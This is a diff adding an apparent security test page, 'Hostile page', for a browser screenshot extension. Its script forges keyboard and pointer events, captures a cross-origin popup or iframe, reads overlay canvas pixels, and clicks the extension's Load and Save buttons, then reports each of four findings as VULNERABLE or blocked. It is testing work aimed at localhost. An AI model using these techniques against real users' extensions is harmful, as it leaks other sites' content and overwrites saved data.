@@ -1,0 +1,180 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Hostile page</title>
+  <style>
+    body { margin: 0; background: #fff; color: #111; font: 14px system-ui, sans-serif; }
+    #frame { position: absolute; left: 0; top: 120px; width: 800px; height: 500px; border: 0; }
+    #harness { position: fixed; left: 8px; bottom: 8px; width: 560px; padding: 8px; background: #f4f4f5; border: 1px solid #ccc; }
+    #harness button { margin: 2px; }
+    #out { white-space: pre-wrap; font: 12px ui-monospace, monospace; max-height: 200px; overflow: auto; }
+  </style>
+</head>
+<body>
+  <p>An ordinary-looking page. Everything below runs as page script, with synthetic events only.</p>
+  <iframe id="frame" title="victim frame"></iframe>
+
+  <div id="harness">
+    <div>
+      Victim URL (another origin): <input id="victim" size="40">
+    </div>
+    <button data-attack="popupCapture">1a Capture victim popup</button>
+    <button data-attack="iframeCapture">1b Capture victim iframe</button>
+    <button data-attack="toggle">2a Spoof Alt+Shift+A</button>
+    <button data-attack="readCanvas">2b Read overlay pixels</button>
+    <button data-attack="load">3 Click Load</button>
+    <button data-attack="save">4 Click Save</button>
+    <div id="out">If the overlay covers these buttons, press Alt+B (Browse) first.</div>
+  </div>
+
+<script>
+// Each attack resolves to { leaked, ...details }. leaked === true means the
+// extension let this page do something it must not. Colors here avoid pure
+// red, which marks the victim's secret.
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+function* walk(root) {
+  for (const el of root.querySelectorAll("*")) {
+    yield el;
+    if (el.shadowRoot) yield* walk(el.shadowRoot); // only open shadow roots are visible to a page
+  }
+}
+const extensionElements = () => [...walk(document)].filter((el) => !el.closest("#harness") && el.id !== "frame");
+
+function key(code, opts = {}) {
+  const init = { code, key: code.replace(/^Key/, "").toLowerCase(), bubbles: true, cancelable: true, composed: true, ...opts };
+  document.body.dispatchEvent(new KeyboardEvent("keydown", init));
+  document.body.dispatchEvent(new KeyboardEvent("keyup", init));
+}
+
+function findButton(name) {
+  return extensionElements().find((el) =>
+    el.tagName === "BUTTON" && (el.textContent.trim() === name || (el.title || "").startsWith(name)));
+}
+
+function canvases() {
+  return extensionElements().filter((el) => el instanceof HTMLCanvasElement && el.width && el.height);
+}
+
+// What this page can read back out of the extension's canvases.
+function readPixels() {
+  let readable = 0, red = 0, ink = 0;
+  const all = canvases();
+  for (const c of all) {
+    let d;
+    try { d = c.getContext("2d")?.getImageData(0, 0, c.width, c.height).data; } catch { continue; }
+    if (!d) continue;
+    readable++;
+    for (let i = 0; i < d.length; i += 4) {
+      if (d[i + 3] > 0) ink++;
+      if (d[i] > 240 && d[i + 1] < 20 && d[i + 2] < 20 && d[i + 3] > 200) red++;
+    }
+  }
+  return { canvases: all.length, readable, red, ink };
+}
+
+async function pollRed(ms) {
+  let px = readPixels();
+  for (let t = 0; t < ms && px.red === 0; t += 250) { await sleep(250); px = readPixels(); }
+  return px;
+}
+
+async function ensureOverlay() {
+  if (findButton("Save") || canvases().length) return true;
+  key("KeyA", { altKey: true, shiftKey: true });
+  await sleep(1500);
+  return Boolean(findButton("Save") || canvases().length);
+}
+
+function fire(target, type, x, y) {
+  const init = { clientX: x, clientY: y, bubbles: true, cancelable: true, composed: true, button: 0, buttons: type.endsWith("up") ? 0 : 1 };
+  const pointerType = { mousedown: "pointerdown", mousemove: "pointermove", mouseup: "pointerup" }[type];
+  target.dispatchEvent(new PointerEvent(pointerType, { ...init, pointerId: 1, isPrimary: true }));
+  target.dispatchEvent(new MouseEvent(type, init));
+}
+
+// Enter capture mode with a spoofed Alt+C and drag across the whole viewport.
+async function syntheticCapture() {
+  key("KeyC", { altKey: true });
+  await sleep(400);
+  const layer = extensionElements().find((el) => getComputedStyle(el).cursor === "crosshair");
+  if (!layer) return { leaked: false, stage: "no capture layer reachable from the page", ...readPixels() };
+  fire(layer, "mousedown", 0, 0);
+  await sleep(100);
+  fire(layer, "mousemove", innerWidth - 1, innerHeight - 1);
+  await sleep(100);
+  fire(layer, "mouseup", innerWidth - 1, innerHeight - 1);
+  const px = await pollRed(6000);
+  return { leaked: px.red > 0, stage: "synthetic drag sent", ...px };
+}
+
+window.attacks = {
+  // Finding 1: capture another window. The popup takes focus, so an unscoped
+  // captureVisibleTab screenshots it instead of this tab.
+  async popupCapture(victimUrl) {
+    const w = window.open(victimUrl, "victim", "popup,width=1000,height=700,left=40,top=40");
+    await sleep(2500);
+    await ensureOverlay();
+    const r = await syntheticCapture();
+    w?.close();
+    return { ...r, popupOpened: Boolean(w) };
+  },
+  // Finding 1: capture a cross-origin iframe, whose pixels the page can't read directly.
+  async iframeCapture(victimUrl) {
+    document.getElementById("frame").src = victimUrl;
+    await sleep(1500);
+    await ensureOverlay();
+    return syntheticCapture();
+  },
+  // Finding 2: spoofed shortcut opens the overlay.
+  async toggle() {
+    key("KeyA", { altKey: true, shiftKey: true });
+    await sleep(1500);
+    const seen = Boolean(findButton("Save") || canvases().length);
+    return { leaked: seen, pageSeesOverlay: seen };
+  },
+  // Finding 2: the page reads what the user drew.
+  async readCanvas() {
+    const px = readPixels();
+    return { leaked: px.ink > 0, ...px };
+  },
+  // Finding 3: the page makes Load pull another origin's saved capture in.
+  async load() {
+    await ensureOverlay();
+    const b = findButton("Load");
+    if (!b) return { leaked: false, stage: "no Load button reachable from the page", ...readPixels() };
+    b.click();
+    const px = await pollRed(4000);
+    return { leaked: px.red > 0, stage: "Load clicked", ...px };
+  },
+  // Finding 4: Save from this page replaces the stored images. The runner
+  // checks storage; by hand, Load on the victim site afterwards.
+  async save() {
+    await ensureOverlay();
+    const b = findButton("Save");
+    if (!b) return { leaked: false, stage: "no Save button reachable from the page" };
+    b.click();
+    await sleep(1500);
+    return { leaked: null, stage: "Save clicked; check whether the victim's saved images survive" };
+  },
+};
+
+const victimInput = document.getElementById("victim");
+const other = new URL(location.href);
+other.hostname = other.hostname === "localhost" ? "127.0.0.1" : "localhost";
+other.pathname = other.pathname.replace(/[^/]*$/, "victim.html");
+victimInput.value = other.href;
+
+document.getElementById("harness").addEventListener("click", async (e) => {
+  const name = e.target.dataset?.attack;
+  if (!name) return;
+  const out = document.getElementById("out");
+  out.textContent = `running ${name}...`;
+  const r = await window.attacks[name](victimInput.value);
+  const verdict = r.leaked === true ? "VULNERABLE" : r.leaked === false ? "blocked" : "check manually";
+  out.textContent = `${name}: ${verdict}\n${JSON.stringify(r, null, 2)}`;
+});
+</script>
+</body>
+</html>
